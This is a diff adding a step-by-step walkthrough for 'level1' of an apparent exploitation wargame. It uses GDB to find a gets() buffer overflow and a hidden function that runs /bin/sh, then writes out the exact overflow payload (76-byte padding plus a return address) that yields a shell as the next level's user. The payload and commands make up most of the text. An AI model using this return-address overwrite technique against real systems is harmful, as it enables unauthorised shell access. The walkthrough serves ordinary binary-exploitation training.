@@ -1,0 +1,16 @@
+# Walkthrough for level1
+
+1. Ran `./level1` with no argument → program waited for input, then quit.
+2. Started GDB with `gdb level1`.
+3. Ran `disas main` → saw `main` only calls `gets()` into an 80-byte buffer, nothing else.
+4. Ran `info function` → found a function called `run`, not called from `main`.
+5. Ran `disas run` → saw it calls `system()` with an address as argument.
+6. Ran `x/s 0x8048584` on that address → confirmed the string is `"/bin/sh"`.
+7. Needed to overwrite EIP to jump to `run` instead of returning normally (buffer overflow via `gets`).
+8. Created a payload with `python -c 'print "B"*80' > /tmp/payload`.
+9. Ran `r < /tmp/payload` in GDB → got a segfault, EIP overwritten with `0x42424242`.
+10. Reduced the payload with `python -c 'print "B"*76' > /tmp/payload`.
+11. Ran `r < /tmp/payload` again → got a different crash (`SIGILL` in `libc`), confirming EIP offset is `76`.
+12. Built the final payload with `python -c 'print "B"*76+"\x44\x84\x04\x08"' > /tmp/payload` (76 `B` bytes + address of `run` in little-endian).
+13. Ran `cat /tmp/payload - | ./level1` to keep stdin open after the overflow.
+14. Got a shell, checked with `whoami` → confirmed `level2`.
